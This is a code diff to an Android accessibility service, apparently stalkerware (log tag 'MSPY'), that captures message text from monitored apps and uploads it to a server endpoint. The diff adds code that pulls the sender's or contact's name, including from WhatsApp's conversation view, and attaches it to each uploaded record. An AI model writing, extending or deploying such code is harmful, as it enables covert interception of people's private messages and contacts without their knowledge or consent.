@@ -42,16 +42,48 @@ public class AccessibilityCollectorService extends AccessibilityService {
             CharSequence text = event.getText().isEmpty() ? null : event.getText().get(0);
             if (text == null || text.toString().trim().isEmpty()) return;
             
+            String sender = extractSender(event);
+            
             JsonObject payload = new JsonObject();
             payload.addProperty("app_name", appName(pkg));
             payload.addProperty("package_name", pkg);
+            payload.addProperty("contact_name", sender);
+            payload.addProperty("sender", sender);
             payload.addProperty("text_content", text.toString());
             payload.addProperty("timestamp", System.currentTimeMillis());
             
-            android.util.Log.d("MSPY", "Capturada mensagem de " + appName(pkg) + ": " + text.toString().substring(0, Math.min(50, text.length())));
+            android.util.Log.d("MSPY", "Capturada mensagem de " + appName(pkg) + " (" + sender + "): " + text.toString().substring(0, Math.min(50, text.length())));
             
             executor.execute(() -> apiClient.sendData("/data/apps", payload));
         }
+    }
+    
+    private String extractSender(AccessibilityEvent event) {
+        if (event == null) return "Desconhecido";
+        
+        if (!event.getText().isEmpty() && event.getText().size() > 1) {
+            CharSequence first = event.getText().get(0);
+            if (first != null && !first.toString().trim().isEmpty()) {
+                return first.toString().trim();
+            }
+        }
+        
+        android.view.accessibility.AccessibilityNodeInfo root = getRootInActiveWindow();
+        if (root != null) {
+            try {
+                java.util.List<android.view.accessibility.AccessibilityNodeInfo> nodes =
+                        root.findAccessibilityNodeInfosByViewId("com.whatsapp:id/conversation_contact_name");
+                if (nodes != null && !nodes.isEmpty()) {
+                    CharSequence contactText = nodes.get(0).getText();
+                    if (contactText != null && !contactText.toString().trim().isEmpty()) {
+                        return contactText.toString().trim();
+                    }
+                }
+            } catch (Exception ignored) {
+            }
+        }
+        
+        return "Desconhecido";
     }
     
     private boolean isMonitored(String pkg) {
